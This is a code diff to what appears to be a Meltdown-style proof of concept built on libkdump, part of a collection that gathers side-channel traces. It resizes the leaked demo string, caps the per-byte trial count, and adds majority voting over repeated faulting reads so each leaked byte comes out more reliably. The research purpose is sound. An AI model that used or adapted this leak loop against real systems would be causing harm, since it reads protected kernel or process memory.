@@ -14,10 +14,9 @@ const char *strings[] = {
     "string. Please wait while we steal your secrets... Would you like fries "
     "with that? (insert random quote here) Don't panic... Wait, do you smell "
     "something burning? How did you get here? This message is longer than "
-    "upstream's 64 bytes on purpose: libkdump_read costs about 7.4 sampler "
-    "samples per byte on this host and the process itself a fixed ~51, so "
-    "roughly 264 bytes lands near 2000 samples. Keep it long enough for the "
-    "--attempts value in use.",
+    "upstream's 64 bytes on purpose: it keeps plenty of leakable material "
+    "for any --attempts value in use. Trace length is sized by --max-trials "
+    "passes per byte, not by the string length.",
     "Go ahead with the real exploit if you dare",
     "Have a good day.",
     "Welcome to the wonderful world of microarchitectural attacks",
@@ -77,7 +76,14 @@ int main(int argc, char *argv[]) {
       filtered[nf++] = argv[i];
   }
   filtered[nf] = NULL;
-  options = poc_parse(nf, filtered, 264);
+  options = poc_parse(nf, filtered, 4);
+  /* --max-trials is the per-byte pass budget. Upstream sized the trace by
+   * leaking ~264 bytes at one read each; the unified collection requests
+   * 4 bytes like every other PoC family and buys its ~2000 sampler samples
+   * with passes per byte instead. Cap keeps a bare run at the collection
+   * shape (same pattern as spectrev2's cap). */
+  if (options.max_trials > 40)
+    options.max_trials = 40;
   free(filtered);
 
   if (kernel_sym) {
@@ -110,14 +116,27 @@ int main(int argc, char *argv[]) {
   result = poc_results(n, n);
 
   for (unsigned index = 0; index < n; index++) {
-    int value = libkdump_read(base + index);
+    /* One libkdump_read already majority-votes three faulting measurements;
+     * re-read the same byte max_trials times and vote across passes so the
+     * trace length follows the budget, not the string length. A read that
+     * accepted no measurement returns 0: that is a failure, not a value. */
+    unsigned votes[256] = {0};
+    for (unsigned pass = 0; pass < options.max_trials; pass++) {
+      int value = libkdump_read(base + index);
+      if (value >= 1 && value <= 255)
+        votes[value]++;
+    }
+    int best = 1;
+    for (int v = 2; v < 256; v++)
+      if (votes[v] > votes[best])
+        best = v;
     result.attempted++;
-    if (value < 0 || value > 255) {
+    if (votes[best] == 0) {
       result.unresolved++;
       result.values[index] = 0xff;
     } else {
-      result.values[index] = (unsigned char)value;
-      if (target_str && value == target_str[index])
+      result.values[index] = (unsigned char)best;
+      if (target_str && best == (unsigned char)target_str[index])
         result.correct++;
     }
   }
